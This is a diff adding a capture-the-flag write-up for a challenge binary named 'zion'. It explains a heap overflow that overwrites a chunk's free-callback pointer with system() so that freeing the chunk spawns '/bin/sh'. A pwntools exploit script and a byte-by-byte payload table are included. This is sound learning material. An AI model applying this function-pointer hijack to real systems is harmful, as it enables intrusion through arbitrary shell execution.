@@ -1,0 +1,57 @@
+# Bonus01 — Zion (Heap Overflow via `free_block` Callback Overwrite)
+
+## 1. Vulnerability & Binary Analysis
+
+The `zion` binary implements a custom heap allocator with a block structure that stores a **function pointer callback** alongside each allocated chunk's metadata. Every chunk created via `alloc_block` is assigned a default callback — `default_on_free` — which is invoked automatically by `free_block` whenever that chunk is freed.
+
+This design introduces a classic **heap overflow** vulnerability: because chunk metadata (including the `default_on_free` function pointer) is stored adjacent to the user-controlled data region, writing past the bounds of one chunk allows an attacker to corrupt the metadata of the *next* chunk in memory.
+
+* **Vulnerable function:** `alloc_block` (chunk allocation) / `free_block` (callback invocation on free)
+* **Primitive:** Heap-based buffer overflow into adjacent chunk metadata
+* **Target:** The `default_on_free` function pointer stored in the next chunk's header
+* **Chunk size involved:** `0x30`-sized memory chunk (the second allocated block)
+
+## 2. Exploitation Strategy (Function Pointer Hijack)
+
+The exploit relies on the fact that `free_block` blindly calls whatever function pointer is stored in the chunk's `default_on_free` field, with an attacker-influenced argument.
+
+1. **Allocate two chunks:** The first allocation gives us the overflow primitive; the second allocation (the `0x30`-sized chunk) is the one whose metadata we corrupt.
+2. **Overflow into the second chunk's header:** By writing more data into the first chunk than its buffer allows, the overflow spills into the adjacent `0x30` chunk and reaches its `default_on_free` field.
+3. **Overwrite `default_on_free` with `system`:** We replace the stored callback address with the address of `system()` from `libc`.
+4. **Control the argument:** The argument passed to the hijacked callback is the pointer to the **beginning of that same chunk** — so we place a command string (`/bin/sh`) at the start of the chunk's data region, making the eventual call equivalent to `system("/bin/sh")`.
+5. **Trigger the call:** When the program later calls `free_block` on this chunk, it invokes `default_on_free(chunk_start)`, which is now `system("/bin/sh")`, handing us a shell.
+
+## 3. Exploit Script
+
+```python
+from pwn import *
+#context.terminal = ["tmux", "new-window"]
+context.terminal = ['tmux', 'splitw', '-h']
+
+p = process('./zion')
+#p = gdb.debug('./zino', gdbscript='continue')
+
+payload = 80 * b'a' + b'/bin/sh\x00' + 16 * b'a' + p64(0x7ffff7c58750)
+
+p.recv()
+#gdb.attach(p)
+p.sendline(b'abcd')
+p.recv()
+#gdb.attach(p)
+p.sendline(payload)
+
+p.interactive()
+```
+
+### Payload Breakdown
+
+| Offset | Content | Purpose |
+|---|---|---|
+| `0x00` – `0x4F` (80 bytes) | `b'a' * 80` | Padding to fill the first chunk and reach the start of the second (`0x30`) chunk's data region |
+| `0x50` – `0x57` | `b'/bin/sh\x00'` | Command string placed at the beginning of the target chunk — becomes the argument passed to the hijacked callback |
+| `0x58` – `0x67` (16 bytes) | `b'a' * 16` | Padding to align and overwrite remaining chunk metadata up to the callback field |
+| `0x68` – `0x6F` | `p64(0x7ffff7c58750)` | Overwrites `default_on_free` with the address of `system()` in `libc` |
+
+## 4. Flag Retrieval
+
+Triggering `free_block` on the corrupted chunk invokes `system("/bin/sh")` in place of `default_on_free`, dropping into an interactive shell from which the flag can be read directly.
